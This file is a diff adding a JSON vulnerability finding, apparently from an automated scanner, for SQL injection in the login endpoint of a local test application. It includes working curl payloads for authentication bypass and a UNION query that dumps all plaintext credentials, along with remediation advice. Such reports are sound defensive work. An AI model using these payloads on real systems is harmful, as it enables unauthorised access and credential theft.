@@ -1,0 +1,76 @@
+{
+	"id": "fnd_b72f64c8",
+	"title": "SQL injection in POST /login (username and password) enables authentication bypass and plaintext credential disclosure",
+	"severity": "high",
+	"cvss": 9.1,
+	"cwe": "CWE-89",
+	"owasp": "A03:2021",
+	"vuln_class": "sqli",
+	"asset_ids": [
+		"ast_c93d7c04",
+		"ast_00117abf"
+	],
+	"endpoint": "http://127.0.0.1:18080/login",
+	"parameter": "username, password",
+	"status": "candidate",
+	"confidence": "unverified",
+	"proof_basis": "static_unexecuted",
+	"preconditions": "None. Unauthenticated network access to POST /login over HTTP. No cookies, session or credentials required.",
+	"evidence": [
+		{
+			"id": "ev_3c4cbb60",
+			"kind": "http_response",
+			"title": "Baseline: wrong password for existing user is rejected (Invalid credentials)",
+			"source": "webscanner",
+			"command": "curl -sS -i -X POST --data-urlencode 'username=admin' --data-urlencode 'password=wrongpassword' http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_3c4cbb60-ev-login-baseline.txt",
+			"sha256": "0bb5b23243c701a268a864d2a3de4b276126180b8981d42bd6a62629549b3d0f",
+			"size": 561,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:10:34"
+		},
+		{
+			"id": "ev_d423f022",
+			"kind": "http_response",
+			"title": "Authentication bypass: username=' OR '1'='1' -- returns Welcome, admin (admin)",
+			"source": "webscanner",
+			"command": "curl -sS -i -X POST --data-urlencode \"username=' OR '1'='1' --\" --data-urlencode 'password=x' http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_d423f022-ev-login-sqli-bypass.txt",
+			"sha256": "5823653a09e777020cf6004d6abde96ef953319cbc8f1701fb9d70123eacf81f",
+			"size": 564,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:10:34"
+		},
+		{
+			"id": "ev_7d4c2b5a",
+			"kind": "http_response",
+			"title": "UNION extraction through the same injection dumps all plaintext credentials",
+			"source": "webscanner",
+			"command": "curl -sS -i -X POST --data-urlencode \"username=' OR 1=0 UNION SELECT 1,(SELECT group_concat(username||':'||password||':'||role) FROM users),'x' --\" --data-urlencode 'password=x' http://127.0.0.1:18080/login",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_7d4c2b5a-ev-login-sqli-credential-dump.txt",
+			"sha256": "3455990e18e56497891839cdee392f07af7256be7894e9937a2ef089cc81bb49",
+			"size": 594,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:10:35"
+		},
+		{
+			"id": "ev_1dae19a9",
+			"kind": "note",
+			"title": "White-box confirmation: handle_login() interpolates both parameters unescaped",
+			"source": "webscanner",
+			"artifact": "./.exocomp/evidence/fnd_b72f64c8/ev_1dae19a9-ev-source-excerpts.md",
+			"sha256": "59c8e6827aa43586548ebb77fe0d71c7c0b5e0450adea140937c11e0a58acaad",
+			"size": 4497,
+			"content_type": "text/markdown",
+			"created_at": "2026-12-14 20:10:35"
+		}
+	],
+	"reproduction": "1) Baseline (verifies the oracle discriminates):\n   curl -sS -i -X POST --data-urlencode 'username=admin' --data-urlencode 'password=wrongpassword' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eInvalid credentials.\u003c/p\u003e\"\n\n2) Authentication bypass (username parameter):\n   curl -sS -i -X POST --data-urlencode \"username=' OR '1'='1' --\" --data-urlencode 'password=x' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e\"\n   Any password value works.\n\n3) Authentication bypass (password parameter, independent injection point):\n   curl -sS -i -X POST --data-urlencode 'username=alice' --data-urlencode \"password=' OR '1'='1\" http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eWelcome, admin (admin).\u003c/p\u003e\"\n\n4) Error-based confirmation:\n   curl -sS -i -X POST --data-urlencode \"username=admin'\" --data-urlencode 'password=x' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 500 Internal Server Error, body \"SQL error: unrecognized token: \\\"x'\\\"\"\n\n5) Data extraction (full plaintext credential dump) - uses the same UNION technique as the /search finding:\n   curl -sS -i -X POST --data-urlencode \"username=' OR 1=0 UNION SELECT 1,(SELECT group_concat(username||':'||password||':'||role) FROM users),'x' --\" --data-urlencode 'password=x' http://127.0.0.1:18080/login\n   -\u003e HTTP/1.0 200 OK, body contains \"\u003cp\u003eWelcome, admin:admin:admin,alice:wonderland:user (x).\u003c/p\u003e\"",
+	"impact": "Complete bypass of the authentication check: any password is accepted for the first user row in the table, returning \"Welcome, admin (admin)\" and disclosing the username and role. Because the query result is echoed back, the same injection is a two-parameter UNION/SELECT oracle that dumps every account and its plaintext password from the users table (\"admin:admin:admin,alice:wonderland:user\") without any credential guessing. An unauthenticated attacker therefore obtains full plaintext credentials for all accounts, which are additionally reusable against any other system where the same secrets are used. Attacker cost is one unauthenticated HTTP request.",
+	"remediation": "Use a parameterised/prepared statement instead of f-string interpolation, e.g. connection.execute(\"SELECT id, username, role FROM users WHERE username = ? AND password = ?\", (username, password)). Store passwords with a memory-hard KDF (argon2id/bcrypt/scrypt) instead of plaintext comparison; return a single generic \"Invalid credentials\" message with no SQL error text; never echo query results (username/role) that are derived from injectable input; and serve the login form over TLS.",
+	"counterevidence": "Mitigating factors recorded as facts: (a) the application issues no session cookie or token and performs no authorization checks on any route, so a successful bypass grants no access to protected functionality - the demonstrable impact is credential/oracle disclosure; (b) the endpoint is served over cleartext HTTP only (already recorded as fnd_35d21755).",
+	"source_scan_id": "disc2-web-auth",
+	"created_at": "2026-12-14 20:10:31",
+	"updated_at": "2026-12-14 20:10:35",
+	"verified_at": "0001-01-01 00:00:00"
+}
